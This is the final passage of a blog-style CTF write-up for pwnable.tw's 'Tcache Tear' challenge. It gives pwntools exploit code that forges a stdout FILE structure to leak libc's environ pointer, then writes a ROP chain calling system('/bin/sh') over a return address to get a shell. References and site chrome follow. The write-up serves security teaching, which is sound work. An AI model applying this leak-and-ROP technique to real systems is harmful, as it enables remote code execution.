+<p>Next, we need a stack address. <code>environ</code> in libc holds one. To print it, we overwrite the beginning of <code>stdout</code>:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>fake_stdout</span><span class="z-3"> =</span><span class="z-2"> flat</span><span class="z-3">(</span></span>
+<span class="giallo-l"><span class="z-7">    0x</span><span class="z-10">FBAD1800</span><span class="z-3">,</span><span class="z-1 z-i">                 # _flags</span></span>
+<span class="giallo-l"><span class="z-10">    0</span><span class="z-3">,</span><span class="z-10"> 0</span><span class="z-3">,</span><span class="z-10"> 0</span><span class="z-3">,</span><span class="z-1 z-i">                    # _IO_read_*: not used</span></span>
+<span class="giallo-l"><span class="z-2">    libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">environ</span><span class="z-3">&quot;],</span><span class="z-1 z-i">        # _IO_write_base</span></span>
+<span class="giallo-l"><span class="z-2">    libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">environ</span><span class="z-3">&quot;] +</span><span class="z-10"> 8</span><span class="z-3">,</span><span class="z-1 z-i">    # _IO_write_ptr</span></span>
+<span class="giallo-l"><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">70</span><span class="z-3">,</span><span class="z-2"> libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">_IO_2_1_stdout_</span><span class="z-3">&quot;],</span><span class="z-2"> fake_stdout</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span>leaked_environ</span><span class="z-3"> =</span><span class="z-2"> u64</span><span class="z-3">(</span><span class="z-2">io</span><span class="z-3">.</span><span class="z-2">recvn</span><span class="z-3">(</span><span class="z-10">8</span><span class="z-3">))</span></span></code></pre>
+<p>The data between <code>_IO_write_base</code> and <code>_IO_write_ptr</code> is the output that is not printed yet. So, the next <code>puts</code>, which prints <code>Done !</code>, sends the 8 bytes at <code>environ</code> first.</p>
+<p>"Malloc" is always called from the same place in <code>main</code>, so the distance between this stack address and its return address does not change. In gdb, it is <code>0x110</code>:</p>
+<pre class="giallo z-code" data-lang="python"><code data-lang="python"><span class="giallo-l"><span>rop</span><span class="z-3"> =</span><span class="z-2"> ROP</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">)</span></span>
+<span class="giallo-l"><span>chain</span><span class="z-3"> =</span><span class="z-2"> flat</span><span class="z-3">(</span></span>
+<span class="giallo-l"><span class="z-2">    rop</span><span class="z-3">.</span><span class="z-2">find_gadget</span><span class="z-3">([&quot;</span><span class="z-6">pop rdi</span><span class="z-3">&quot;, &quot;</span><span class="z-6">ret</span><span class="z-3">&quot;])[</span><span class="z-10">0</span><span class="z-3">],</span></span>
+<span class="giallo-l"><span class="z-2">    next</span><span class="z-3">(</span><span class="z-2">libc</span><span class="z-3">.</span><span class="z-2">search</span><span class="z-3">(</span><span class="z-7">b</span><span class="z-3">&quot;</span><span class="z-6">/bin/sh</span><span>\x00</span><span class="z-3">&quot;)),</span></span>
+<span class="giallo-l"><span class="z-2">    rop</span><span class="z-3">.</span><span class="z-2">find_gadget</span><span class="z-3">([&quot;</span><span class="z-6">ret</span><span class="z-3">&quot;])[</span><span class="z-10">0</span><span class="z-3">],</span><span class="z-1 z-i">  # align the stack for system()</span></span>
+<span class="giallo-l"><span class="z-2">    libc</span><span class="z-3">.</span><span class="z-9">sym</span><span class="z-3">[&quot;</span><span class="z-6">system</span><span class="z-3">&quot;],</span></span>
+<span class="giallo-l"><span class="z-3">)</span></span>
+<span class="giallo-l"><span class="z-2">write</span><span class="z-3">(</span><span class="z-7">0x</span><span class="z-10">40</span><span class="z-3">,</span><span class="z-2"> leaked_environ</span><span class="z-3"> -</span><span class="z-7"> 0x</span><span class="z-10">110</span><span class="z-3">,</span><span class="z-2"> chain</span><span class="z-3">)</span></span></code></pre>
+<p>The write starts at the return address and goes up, so it does not touch a canary. When "Malloc" returns, the chain runs, and we get a shell.</p>
+<h2 id="references"><a class="zola-anchor" href="#references" aria-label="Link to this section">#</a>
+References</h2>
+<ul>
+<li><a rel="noopener external" target="_blank" href="https://hackmd.io/@dennisliuu-github/HJ_Pmt9Wo#Tcache-Tear">Dennis Liu's writeup of Tcache Tear</a></li>
+<li><a rel="noopener external" target="_blank" href="https://xuanxuanblingbling.github.io/ctf/pwn/2020/03/13/tcache/">xuanxuanblingbling's writeup of Tcache Tear</a></li>
+<li><a rel="noopener external" target="_blank" href="https://ctf-wiki.org/pwn/linux/user-mode/heap/ptmalloc2/implementation/tcache/">CTF Wiki: tcache</a></li>
+</ul>
+
+  
+<nav class="site-prev-next" aria-label="More posts"><a href="https://shengtuo.me/blog/pwnable-tw/re-alloc/">← Older: re-alloc</a><a href="https://shengtuo.me/blog/pwnable-tw/3x17/">Newer: 3x17 →</a>
+</nav>
+
+<section class="site-comments" aria-labelledby="comments-title">
+  <h2 id="comments-title">Comments</h2>
+  <div class="giscus" id="comments"
+    data-repo="h1994st/h1994st.github.io" data-repo-id="MDEwOlJlcG9zaXRvcnk1NDYyMzcwMw=="
+    data-category="Announcements" data-category-id="DIC_kwDOA0F9184DOYmm"
+    data-mapping="specific" data-term="blog/pwnable-tw/tcache-tear/" data-strict="1"
+    data-input-position="top" data-lang="en"
+    data-theme-dark="https://shengtuo.me/css/giscus/dark.css"
+    data-theme-light="https://shengtuo.me/css/giscus/light.css">
+    <p>Comments live in <a href="https://github.com/h1994st/h1994st.github.io/discussions">GitHub Discussions</a>.</p>
+  </div>
+</section>
+<script type="module" src="https://shengtuo.me/js/site/comments.js"></script>
+
+
+</main>
+
+  <footer class="f-footer"><div class="f-footer__cats" aria-hidden="true"></div>
+  <ul class="f-social site-footer-social" aria-label="Elsewhere">
+    <li><a class="f-social__link" href="https://github.com/h1994st" rel="me noopener"><span class="f-icon f-icon--github" aria-hidden="true"></span><span class="f-visually-hidden">GitHub</span></a></li>
+    <li><a class="f-social__link" href="https://scholar.google.com/citations?user=VOefXMMAAAAJ" rel="me noopener"><span class="f-icon f-icon--google-scholar" aria-hidden="true"></span><span class="f-visually-hidden">Google Scholar</span></a></li>
+    <li><a class="f-social__link" href="https://www.linkedin.com/in/shengtuo/" rel="me noopener"><span class="f-icon f-icon--linkedin" aria-hidden="true"></span><span class="f-visually-hidden">LinkedIn</span></a></li>
+    <li><a class="f-social__link" href="https://x.com/nu1lptr_ext" rel="me noopener"><span class="f-icon f-icon--x" aria-hidden="true"></span><span class="f-visually-hidden">X</span></a></li>
+    <li><a class="f-social__link" href="https://www.instagram.com/hst_nullderef/" rel="me noopener"><span class="f-icon f-icon--instagram" aria-hidden="true"></span><span class="f-visually-hidden">Instagram</span></a></li>
+  </ul>
+  <p class="site-footer-links"><a href="https://shengtuo.me/blog/">Blog</a> · <a href="https://shengtuo.me/notebook/">Notebook</a> · <a href="https://shengtuo.me/misc/">Misc.</a> · 
+    <a href="https://shengtuo.me/atom.xml">Feed</a>
+  </p>
+  <p>© 2027 Shengtuo Hu</p>
+</footer>
+
+  <dialog class="f-sheet" id="site-search" aria-label="Search" data-index="https://shengtuo.me/search_index.en.json">
+  <div class="f-sheet__panel">
+    <input class="f-input f-search" type="search" placeholder="Search posts and notes" aria-label="Search" autocomplete="off" />
+    <p class="f-meta site-search-status" role="status"></p>
+    <ol class="site-search-results"></ol>
+  </div>
+</dialog>
+<script type="module" src="https://shengtuo.me/js/site/search.js"></script>
+
+  
+  <script type="module" src="https://shengtuo.me/vendor/facet/dist/js/facet.js"></script>
+  <script type="module" src="https://shengtuo.me/js/site/cats.js"></script>
+  <script type="module" src="https://shengtuo.me/js/site/code-copy.js"></script><script type="module" src="https://shengtuo.me/js/site/share.js"></script>
+
+</body>
+</html>
